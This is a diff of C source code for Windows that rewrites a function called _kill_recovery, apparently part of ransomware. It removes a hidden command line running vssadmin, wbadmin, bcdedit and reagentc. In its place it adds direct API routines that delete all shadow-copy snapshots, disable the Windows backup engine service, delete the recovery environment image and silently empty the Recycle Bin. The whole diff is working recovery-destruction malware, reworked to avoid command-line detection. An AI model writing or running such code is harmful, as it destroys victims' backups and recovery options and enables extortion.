@@ -1,4 +1,61 @@
 #include "sysc.h"
+#include <vsbackup.h>
+#pragma comment(lib, "vssapi.lib")
+
+static void _kill_vss(void) {
+    IVssBackupComponents* b = 0;
+    if (FAILED(CreateVssBackupComponents(&b))) return;
+    do {
+        if (FAILED(b->InitializeForBackup(0))) break;
+        if (FAILED(b->SetContext(VSS_CTX_BACKUP))) break;
+        IEnumVSSObjectNames* e = 0;
+        if (FAILED(b->Query(GUID_NULL, VSS_OBJECT_SNAPSHOT, 0, &e)) || !e) break;
+        VSS_OBJECT_UNION u; ULONG f = 0;
+        for (;;) {
+            ZeroMemory(&u, sizeof(u));
+            if (e->Next(1, &u, &f) != S_OK || !f) break;
+            if (u.ObjType == VSS_OBJECT_SNAPSHOT) {
+                LONG n = 0;
+                b->DeleteSnapshots(u.Snap.m_SnapshotSetId, VSS_SNAPSHOT_DELETE_ALL, TRUE, &n);
+                VssFreeSnapshotProperties(&u.Snap);
+            }
+        }
+        e->Release();
+    } while (0);
+    if (b) b->Release();
+}
+
+static void _kill_wbengine(void) {
+    HKEY k;
+    if (pRegCreateKeyExW(HKEY_LOCAL_MACHINE, L"SYSTEM\\CurrentControlSet\\Services\\wbengine", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == 0) {
+        DWORD four = 4;
+        pRegSetValueExW(k, L"Start", 0, REG_DWORD, (const BYTE*)&four, 4);
+        pRegCloseKey(k);
+    }
+}
+
+static void _kill_winre(void) {
+    WCHAR base[MAX_PATH], p[MAX_PATH];
+    if (!GetSystemDirectoryW(base, MAX_PATH)) return;
+    lstrcpyW(p, base); lstrcatW(p, L"\\Recovery\\winre.wim"); DeleteFileW(p);
+    lstrcpyW(p, base); lstrcatW(p, L"\\Recovery\\ReAgent.xml"); DeleteFileW(p);
+    lstrcpyW(p, base); lstrcatW(p, L"\\Recovery\\WinRE.wim"); DeleteFileW(p);
+}
+
+static void _kill_recycle(void) {
+    WCHAR p[MAX_PATH + 2];
+    if (!GetEnvironmentVariableW(L"SystemDrive", p, MAX_PATH)) return;
+    lstrcatW(p, L"\\$Recycle.Bin\\*");
+    p[lstrlenW(p) + 1] = 0;
+    SHFILEOPSTRUCTW o;
+    ZeroMemory(&o, sizeof(o));
+    o.wFunc = FO_DELETE;
+    o.pFrom = p;
+    o.fFlags = FOF_NOCONFIRMATION | FOF_SILENT | FOF_NOERRORUI;
+    SHFileOperationW(&o);
+}
+
+
 void _kill_recovery(void){
     HKEY k;
     if(pRegCreateKeyExW(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\SystemRestore", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == 0){
@@ -7,13 +64,8 @@ void _kill_recovery(void){
         pRegSetValueExW(k, L"DisableConfig", 0, REG_DWORD, (const BYTE*)&one, 4);
         pRegCloseKey(k);
     }
-    WCHAR cl[1024];
-    lstrcpyW(cl, L"cmd.exe /c vssadmin delete shadows /all /quiet & wbadmin delete catalog -quiet & bcdedit /set {default} recoveryenabled No & bcdedit /set {default} bootstatuspolicy ignoreallfailures & reagentc /disable & rd /s /q %SystemDrive%\\$Recycle.Bin");
-    STARTUPINFOW si; ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si);
-    si.dwFlags = STARTF_USESHOWWINDOW; si.wShowWindow = SW_HIDE;
-    PROCESS_INFORMATION pi;
-    if(CreateProcessW(0, cl, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)){
-        WaitForSingleObject(pi.hProcess, 180000);
-        CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
-    }
+    _kill_vss();
+    _kill_wbengine();
+    _kill_winre();
+    _kill_recycle();
 }
